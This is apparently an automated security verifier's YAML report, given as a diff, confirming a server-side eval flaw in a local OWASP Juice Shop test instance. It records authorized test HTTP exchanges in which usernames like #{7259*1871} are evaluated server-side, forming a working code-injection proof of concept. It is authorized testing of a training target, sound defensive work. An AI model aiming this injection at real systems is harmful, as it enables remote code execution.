@@ -1,0 +1,4426 @@
+meta:
+  schema_version: 1
+  generated: '2026-12-21T13:45:45.500459Z'
+  verifier_version: 0.1.0a1 (c9c5d3d9, 2026-12-21)
+  model: claude-sonnet-5
+  profile: claude
+  model_effort: low
+  model_calls: 33
+  source_assessment: /home/runner/work/appsec-analyzer-test/appsec-analyzer-test/results/juice-shop/standard/20261220-120639_dev_125e6e13/appsec-assessment-juice-shop-standard.yaml
+  source_assessment_sha256: d55b9b222ad13b4394a0ba3059572de08492f83cbabf93e169e95efcf4245fc9
+  target:
+    base_url: http://127.0.0.1:32768
+    environment: local
+    reachable: null
+    detected_build: null
+    build_match: unknown
+  scope:
+    file: /home/runner/work/appsec-analyzer-test/appsec-analyzer-test/.work/runs/juice-shop/standard/20261221-134519/verification/scope.yaml
+    sha256: 688e40b9e96bd5794cbc38c21665cf1d0c2a4159849df5d92792ab9ff0e1a815
+    owner: appsec-analyzer-test suite
+    window_from: '2026-12-21T13:40:37Z'
+    window_until: '2026-12-22T01:45:37Z'
+  authorization:
+    confirmed: true
+    mode: ci-flag
+    at: '2026-12-21T13:45:38.634906Z'
+  limits:
+    max_requests: 2000
+    max_attempts: 12
+    max_calls: 500
+    max_duration_s: 900.0
+    rate_rps: 5
+    cost_limit_usd: 30.0
+  identities:
+  - role: account-1
+    authenticated: true
+  - role: account-2
+    authenticated: true
+  - role: admin-1
+    authenticated: true
+  summary:
+    confirmed: 2
+    shown_without_exploit: 0
+    not_reproducible: 0
+    blocked: 0
+    inconclusive: 1
+    not_attempted: 0
+    total: 3
+  safety:
+    mode: intrusive
+    read_only: false
+    access_restrictions_assumed: true
+    destructive_actions: forbidden
+    state_changes_cleaned: false
+  contacted_target: true
+  interrupted: false
+  earlier_hints: true
+  model_phases:
+    Test agent:
+      calls: 25
+      seconds: 180.145
+      usd: 0.7913186000000001
+    Technical QA:
+      calls: 1
+      seconds: 7.65
+      usd: 0.065758
+    Presentation:
+      calls: 3
+      seconds: 37.446
+      usd: 0.2682338
+    Evidence QA:
+      calls: 2
+      seconds: 5.789
+      usd: 0.23161199999999998
+  api_prices: true
+  show_costs: true
+results:
+- result_id: VF-001
+  finding_ref:
+    id: T-008
+    match_key: routes/userprofile.ts|code-eval
+    instance: routes/userProfile.ts:65
+    title: Server-side eval of user profile username — routes/userProfile.ts:65
+    cwe: CWE-95
+    variant: variant-001
+    variant_digest: 5117ad971d4ab2cef481e33daeaf8a3e9ff0daf57e9f92b4ea62be70781e7ff8
+  class: injection
+  eligibility:
+    status: dynamic
+    reason: 'proof: mechanism-specific'
+  verdict: confirmed
+  confidence: medium
+  rationale: 'POST /profile with username set to #{expr} arithmetic expressions, read
+    back via GET /profile, produced response length differences that split into stable
+    true/false classes across two repeated control pairs, matching the server-side
+    eval() mechanism at routes/userProfile.ts:65 which evaluates the text inside #{...}
+    from the stored username and reflects it into the rendered page.'
+  proof:
+    checked: true
+    contract: 3
+    steps:
+    - 37
+    - 38
+    - 39
+    - 40
+    - 41
+    - 42
+    - 43
+    - 44
+    - 45
+    - 46
+    - 47
+    - 48
+    - 49
+    - 50
+    - 51
+    - 52
+    - 53
+    - 54
+    - 55
+    - 56
+    kind: boolean
+    form: computed-expression
+    tested_path: /profile
+    variant: variant-001
+    hypothesis: 'Username set to #{expr} via POST /profile is eval()''d server-side
+      on GET /profile, reflecting the arithmetic result in the rendered page.'
+    observation_pointer: null
+    scope: cited requests only
+  identities_used:
+  - account-1
+  state_changes: []
+  deviation: null
+  observations:
+  - 'Control-character probe did not raise a backend engine error for #{ breaks (step
+    16/32 returned 500 but counterpart also behaved non-informatively), so proof relied
+    on the arithmetic expression_template differential instead.'
+  - 'Application screenshot unavailable: no application page showing the confirmed
+    effect was captured; for API-only findings the recorded HTTP exchanges are the
+    primary evidence.'
+  limits_hit: null
+  evidence:
+  - kind: exchange
+    path: evidence/T-008-5117ad971d4ab2ce-exchanges.json
+    redacted: true
+    sha256: c55d6ebf242d91eb95f40cc7a01f3e997671d3ec3da074329892722380de02eb
+  - kind: har
+    path: evidence/T-008-5117ad971d4ab2ce-poc.har
+    redacted: true
+    sha256: 38d5e118f90fbd3aefd120745793b9a401c83d03c9f15b2c49c7617ba8568eee
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-008-5117ad971d4ab2ce-server-side-eval-of-user-profile-username-http-1.png
+    sha256: 3c02d7246d2bcc05ede950894930085cf06e4aeb1191d5fd94d8b266a3f5f5aa
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 4
+    composed_by: verifier
+    overview: true
+  - kind: screenshot
+    path: evidence/T-008-5117ad971d4ab2ce-server-side-eval-of-user-profile-username-http-2.png
+    sha256: 599ec1a324960253b88b594ed29de17fb11ab2cbb90cd37196b1e4f209d346a0
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 2
+    composed_by: test-agent
+    reviewable: true
+  poc:
+    file: evidence/T-008-5117ad971d4ab2ce-poc.har
+    steps:
+    - step: 3
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: false
+    - step: 4
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5126
+        bytes
+      decisive: false
+    - step: 5
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: false
+    - step: 6
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5124
+        bytes
+      decisive: false
+    - step: 7
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: false
+    - step: 8
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5126
+        bytes
+      decisive: false
+    - step: 9
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: false
+    - step: 10
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5124
+        bytes
+      decisive: false
+    - step: 11
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: false
+    - step: 12
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5129
+        bytes
+      decisive: false
+    - step: 13
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: false
+    - step: 14
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5127
+        bytes
+      decisive: false
+    - step: 15
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: false
+    - step: 16
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 500, 1044
+        bytes
+      decisive: false
+    - step: 17
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: false
+    - step: 18
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5124
+        bytes
+      decisive: false
+    - step: 19
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: false
+    - step: 20
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5126
+        bytes
+      decisive: false
+    - step: 21
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: false
+    - step: 22
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5124
+        bytes
+      decisive: false
+    - step: 23
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: false
+    - step: 24
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5126
+        bytes
+      decisive: false
+    - step: 25
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: false
+    - step: 26
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5124
+        bytes
+      decisive: false
+    - step: 27
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: false
+    - step: 28
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5129
+        bytes
+      decisive: false
+    - step: 29
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: false
+    - step: 30
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5127
+        bytes
+      decisive: false
+    - step: 31
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: false
+    - step: 32
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 500, 1044
+        bytes
+      decisive: false
+    - step: 33
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: false
+    - step: 34
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5124
+        bytes
+      decisive: false
+    - step: 37
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: true
+    - step: 38
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5122
+        bytes
+      decisive: true
+    - step: 39
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: true
+    - step: 40
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5109
+        bytes
+      decisive: true
+    - step: 41
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: true
+    - step: 42
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5105
+        bytes
+      decisive: true
+    - step: 43
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: true
+    - step: 44
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5109
+        bytes
+      decisive: true
+    - step: 45
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: true
+    - step: 46
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5105
+        bytes
+      decisive: true
+    - step: 47
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: true
+    - step: 48
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5122
+        bytes
+      decisive: true
+    - step: 49
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: true
+    - step: 50
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5109
+        bytes
+      decisive: true
+    - step: 51
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: true
+    - step: 52
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5105
+        bytes
+      decisive: true
+    - step: 53
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: true
+    - step: 54
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5109
+        bytes
+      decisive: true
+    - step: 55
+      line: http_request POST http://127.0.0.1:32768/profile as account-1 → 302, 30
+        bytes
+      decisive: true
+    - step: 56
+      line: http_request GET http://127.0.0.1:32768/profile as account-1 → 200, 5105
+        bytes
+      decisive: true
+    shown:
+    - step: 37
+      request: 'POST /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 54
+
+        content-type: application/x-www-form-urlencoded
+
+
+        email=vrf4b15d0a3%40test.com&username=vrf4b15d0a3_user'
+      elapsed_ms: 12
+      response: 'HTTP/1.1 302 Found
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        vary: Accept, Accept-Encoding
+
+        content-type: text/plain; charset=utf-8
+
+        content-length: 30
+
+        date: Mon, 21 Dec 2026 13:46:13 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        Found. Redirecting to /profile'
+      role: normal
+      role_label: Set username to a plain baseline value
+      request_excerpt: 'POST /profile HTTP/1.1
+
+
+        email=vrf4b15d0a3@test.com&username=vrf4b15d0a3_user'
+      response_excerpt: 'HTTP/1.1 302 Found
+
+        location: /profile
+
+        content-type: text/plain; charset=utf-8
+
+
+        Found. Redirecting to /profile'
+      facts: []
+    - step: 38
+      request: 'GET /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 18
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-security-policy: img-src ''self'' assets/public/images/uploads/default.svg;
+        script-src ''self'' ''unsafe-eval''
+
+        content-type: text/html; charset=utf-8
+
+        etag: W/"1402-zWP1IgvKIfyy1EqJpIG+R6FG52E"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Mon, 21 Dec 2026 13:46:13 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        <!DOCTYPE html><html lang="en"><head><title>OWASP Juice Shop</title><meta
+        charset="utf-8"><meta name="description" content=""><meta name="keywords"
+        content=""><meta name="viewport" content="width=device-width, initial-scale=1.0"><link
+        rel="icon" type="image/x-icon" href="./assets/public/favicon_js.ico"><link
+        rel="stylesheet" href="/vendor/beercss/beer.min.css"><link rel="stylesheet"
+        href="/vendor/material-icons/material-icons.css"><link rel="stylesheet" href="./assets/public/css/roboto.css"
+        type="text/css"><link rel="stylesheet" href="./assets/public/css/userProfile.css"
+        type="text/css"><script type="module" src="/vendor/beercss/beer.min.js"></script><style>body
+        { background: #303030 !important; color: #FFFFFF !important; }
+
+        article { background: #3e3e3e !important; }
+
+        button.fill { background-color: #4f6f7a !important; color: #FFFFFF !important;
+        }
+
+        .profile-field label { color: #FFFFFF !important; font-size: 13px !important;
+        display: block !important; margin-bottom: 4px; }
+
+        .profile-field input { border: 1px solid #FFFFFF !important; border-radius:
+        4px !important; padding: 12px !important; font-size: 14px !important; color:
+        #FFFFFF !important; background: transparent !important; width: 100% !important;
+        box-sizing: border-box !important; height: auto !important; min-height: 44px
+        !important; }
+
+        .profile-field input::placeholder { color: rgba(255,255,255,0.5); font-size:
+        0.85em; }
+
+        .profile-field { margin-bottom: 12px; }
+
+        .brand { display: flex; align-items: center; gap: 8px; text-dec
+
+        [… characters 1 to 1500 shown of a 5122-byte answer; full response in evidence/T-008-5117ad971d4ab2ce-poc.har]'
+      role: normal
+      role_label: GET profile page with baseline username, no evaluation marker present
+      request_excerpt: GET /profile HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: text/html; charset=utf-8
+
+
+        <!DOCTYPE html><html lang="en"><head><title>OWASP Juice Shop</title>'
+      facts: []
+    - step: 39
+      request: 'POST /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 58
+
+        content-type: application/x-www-form-urlencoded
+
+
+        email=vrf4b15d0a3%40test.com&username=%23%7B7259%2A1871%7D'
+      elapsed_ms: 12
+      response: 'HTTP/1.1 302 Found
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        vary: Accept, Accept-Encoding
+
+        content-type: text/plain; charset=utf-8
+
+        content-length: 30
+
+        date: Mon, 21 Dec 2026 13:46:13 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        Found. Redirecting to /profile'
+      role: attack
+      role_label: 'Set username to #{7259*1871} expression'
+      request_excerpt: 'POST /profile HTTP/1.1
+
+
+        email=vrf4b15d0a3@test.com&username=#{7259*1871}'
+      response_excerpt: 'HTTP/1.1 302 Found
+
+        location: /profile
+
+        content-type: text/plain; charset=utf-8
+
+
+        Found. Redirecting to /profile'
+      facts: []
+    - step: 40
+      request: 'GET /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 17
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-security-policy: img-src ''self'' assets/public/images/uploads/default.svg;
+        script-src ''self'' ''unsafe-eval''
+
+        content-type: text/html; charset=utf-8
+
+        etag: W/"13f5-geaMkdsaOHCS5Ond/U8BLP2Oiyg"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Mon, 21 Dec 2026 13:46:13 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        […]
+
+        class="app-title">OWASP Juice Shop</span></a><div class="max"></div></nav></header><main
+        style="padding: 16px;"><article id="card" style="min-width: 300px; max-width:
+        900px; margin: 24px auto; padding: 24px; border-radius: 12px;"><h5 style="color:
+        #FFFFFF; margin-bottom: 16px;">User Profile</h5><div class="grid"><div class="s12
+        m12 l6"><img class="img-rounded" src="assets/public/images/uploads/default.svg"
+        alt="profile picture" width="90%" height="236" style="margin-right: 5%; margin-left:
+        5%;"><p style="margin-top: 8px; color: #FFFFFF; text-align: center;">13581589</p><form
+        action="./profile/image/file" style="margin-top: 16px; width: 90%; margin-right:
+        auto; margin-left: auto;" method="post" enctype="multipart/form-data"><div
+        class="profile-field"><label for="picture">File Upload:</label><input id="picture"
+        type="file" accept="image/*" name="file" size="150" aria-label="Input for
+        selecting the profile picture"></div><button class="fill" type="submit" style="margin-top:
+        8px; text-transform: capitalize;" aria-label="Button to upload the profile
+        picture">Upload Picture</button></form><div class="breakLine" style="margin-top:
+        12px; margin-bottom: 12px; width: 90%; margin-right: auto; margin-left: auto;"><div
+        class="line"><div></div></div><div class="textOnLine" style="color: #FFFFFF;">or</div><div
+        class="line"><div></div></div></div><form action="./profile/image/url" style="margin-top:
+        8px; width: 90%; margin-right: auto; margin-left: auto;" method="post"><div
+        class="profile-fi
+
+        [… characters 2021 to 3520 shown of a 5109-byte answer; full response in evidence/T-008-5117ad971d4ab2ce-poc.har]'
+      role: outcome
+      role_label: GET profile shows evaluated product 13581589 instead of username
+      request_excerpt: GET /profile HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: text/html; charset=utf-8
+
+
+        <p style="margin-top: 8px; color: #FFFFFF; text-align: center;">⟦13581589⟧</p>'
+      facts:
+      - 'Verifier''s observation: its result returned'
+      - '⟦13581589⟧: Exact product of 7259*1871, proving server-side eval of attacker-supplied
+        usern…'
+    - step: 41
+      request: 'POST /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 58
+
+        content-type: application/x-www-form-urlencoded
+
+
+        email=vrf4b15d0a3%40test.com&username=%23%7B7259%2B1871%7D'
+      elapsed_ms: 12
+      response: 'HTTP/1.1 302 Found
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        vary: Accept, Accept-Encoding
+
+        content-type: text/plain; charset=utf-8
+
+        content-length: 30
+
+        date: Mon, 21 Dec 2026 13:46:14 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        Found. Redirecting to /profile'
+      role: attack
+      role_label: 'Set username to #{7259+1871} expression (false/control branch)'
+      request_excerpt: 'POST /profile HTTP/1.1
+
+
+        email=vrf4b15d0a3@test.com&username=#{7259+1871}'
+      response_excerpt: 'HTTP/1.1 302 Found
+
+        location: /profile
+
+        content-type: text/plain; charset=utf-8
+
+
+        Found. Redirecting to /profile'
+      facts: []
+    - step: 42
+      request: 'GET /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 18
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-security-policy: img-src ''self'' assets/public/images/uploads/default.svg;
+        script-src ''self'' ''unsafe-eval''
+
+        content-type: text/html; charset=utf-8
+
+        etag: W/"13f1-M6JKfuf0r0LYxXKSKpFVgrUhW0Q"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Mon, 21 Dec 2026 13:46:14 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        […]
+
+        class="app-title">OWASP Juice Shop</span></a><div class="max"></div></nav></header><main
+        style="padding: 16px;"><article id="card" style="min-width: 300px; max-width:
+        900px; margin: 24px auto; padding: 24px; border-radius: 12px;"><h5 style="color:
+        #FFFFFF; margin-bottom: 16px;">User Profile</h5><div class="grid"><div class="s12
+        m12 l6"><img class="img-rounded" src="assets/public/images/uploads/default.svg"
+        alt="profile picture" width="90%" height="236" style="margin-right: 5%; margin-left:
+        5%;"><p style="margin-top: 8px; color: #FFFFFF; text-align: center;">9130</p><form
+        action="./profile/image/file" style="margin-top: 16px; width: 90%; margin-right:
+        auto; margin-left: auto;" method="post" enctype="multipart/form-data"><div
+        class="profile-field"><label for="picture">File Upload:</label><input id="picture"
+        type="file" accept="image/*" name="file" size="150" aria-label="Input for
+        selecting the profile picture"></div><button class="fill" type="submit" style="margin-top:
+        8px; text-transform: capitalize;" aria-label="Button to upload the profile
+        picture">Upload Picture</button></form><div class="breakLine" style="margin-top:
+        12px; margin-bottom: 12px; width: 90%; margin-right: auto; margin-left: auto;"><div
+        class="line"><div></div></div><div class="textOnLine" style="color: #FFFFFF;">or</div><div
+        class="line"><div></div></div></div><form action="./profile/image/url" style="margin-top:
+        8px; width: 90%; margin-right: auto; margin-left: auto;" method="post"><div
+        class="profile-field"
+
+        [… characters 2021 to 3520 shown of a 5105-byte answer; full response in evidence/T-008-5117ad971d4ab2ce-poc.har]'
+      role: control
+      role_label: GET profile shows evaluated sum 9130, differing from multiplication
+        result
+      request_excerpt: GET /profile HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: text/html; charset=utf-8
+
+
+        <p style="margin-top: 8px; color: #FFFFFF; text-align: center;">⟦9130⟧</p>'
+      facts:
+      - 'Verifier''s observation: its result returned'
+      - '⟦9130⟧: Exact sum of 7259+1871, distinguishing from multiplication result,
+        repeated for…'
+    - step: 43
+      request: 'POST /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 58
+
+        content-type: application/x-www-form-urlencoded
+
+
+        email=vrf4b15d0a3%40test.com&username=%23%7B7259%2A1872%7D'
+      elapsed_ms: 12
+      response: 'HTTP/1.1 302 Found
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        vary: Accept, Accept-Encoding
+
+        content-type: text/plain; charset=utf-8
+
+        content-length: 30
+
+        date: Mon, 21 Dec 2026 13:46:14 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        Found. Redirecting to /profile'
+      role: attack
+      role_label: 'Second true-condition expression #{7259*1872}'
+      request_excerpt: 'POST /profile HTTP/1.1
+
+
+        email=vrf4b15d0a3@test.com&username=#{7259*1872}'
+      response_excerpt: 'HTTP/1.1 302 Found
+
+        location: /profile
+
+        content-type: text/plain; charset=utf-8
+
+
+        Found. Redirecting to /profile'
+      facts: []
+    - step: 44
+      request: 'GET /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 17
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-security-policy: img-src ''self'' assets/public/images/uploads/default.svg;
+        script-src ''self'' ''unsafe-eval''
+
+        content-type: text/html; charset=utf-8
+
+        etag: W/"13f5-tpVWdw9CBntV92p+66r2WCKjikI"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Mon, 21 Dec 2026 13:46:14 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        […]
+
+        class="app-title">OWASP Juice Shop</span></a><div class="max"></div></nav></header><main
+        style="padding: 16px;"><article id="card" style="min-width: 300px; max-width:
+        900px; margin: 24px auto; padding: 24px; border-radius: 12px;"><h5 style="color:
+        #FFFFFF; margin-bottom: 16px;">User Profile</h5><div class="grid"><div class="s12
+        m12 l6"><img class="img-rounded" src="assets/public/images/uploads/default.svg"
+        alt="profile picture" width="90%" height="236" style="margin-right: 5%; margin-left:
+        5%;"><p style="margin-top: 8px; color: #FFFFFF; text-align: center;">13588848</p><form
+        action="./profile/image/file" style="margin-top: 16px; width: 90%; margin-right:
+        auto; margin-left: auto;" method="post" enctype="multipart/form-data"><div
+        class="profile-field"><label for="picture">File Upload:</label><input id="picture"
+        type="file" accept="image/*" name="file" size="150" aria-label="Input for
+        selecting the profile picture"></div><button class="fill" type="submit" style="margin-top:
+        8px; text-transform: capitalize;" aria-label="Button to upload the profile
+        picture">Upload Picture</button></form><div class="breakLine" style="margin-top:
+        12px; margin-bottom: 12px; width: 90%; margin-right: auto; margin-left: auto;"><div
+        class="line"><div></div></div><div class="textOnLine" style="color: #FFFFFF;">or</div><div
+        class="line"><div></div></div></div><form action="./profile/image/url" style="margin-top:
+        8px; width: 90%; margin-right: auto; margin-left: auto;" method="post"><div
+        class="profile-fi
+
+        [… characters 2021 to 3520 shown of a 5109-byte answer; full response in evidence/T-008-5117ad971d4ab2ce-poc.har]'
+      role: outcome
+      role_label: GET profile shows evaluated product 13588848
+      request_excerpt: GET /profile HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: text/html; charset=utf-8
+
+
+        <p style="margin-top: 8px; color: #FFFFFF; text-align: center;">13588848</p>'
+      facts:
+      - 'Verifier''s observation: its result returned'
+    - step: 45
+      request: 'POST /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 58
+
+        content-type: application/x-www-form-urlencoded
+
+
+        email=vrf4b15d0a3%40test.com&username=%23%7B7259%2B1872%7D'
+      elapsed_ms: 12
+      response: 'HTTP/1.1 302 Found
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        set-cookie: token=[session cookie]; Path=/
+
+        location: /profile
+
+        vary: Accept, Accept-Encoding
+
+        content-type: text/plain; charset=utf-8
+
+        content-length: 30
+
+        date: Mon, 21 Dec 2026 13:46:14 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        Found. Redirecting to /profile'
+      role: attack
+      role_label: 'Second false-condition expression #{7259+1872}'
+      request_excerpt: 'POST /profile HTTP/1.1
+
+
+        email=vrf4b15d0a3@test.com&username=#{7259+1872}'
+      response_excerpt: 'HTTP/1.1 302 Found
+
+        location: /profile
+
+        content-type: text/plain; charset=utf-8
+
+
+        Found. Redirecting to /profile'
+      facts: []
+    - step: 46
+      request: 'GET /profile HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 18
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-security-policy: img-src ''self'' assets/public/images/uploads/default.svg;
+        script-src ''self'' ''unsafe-eval''
+
+        content-type: text/html; charset=utf-8
+
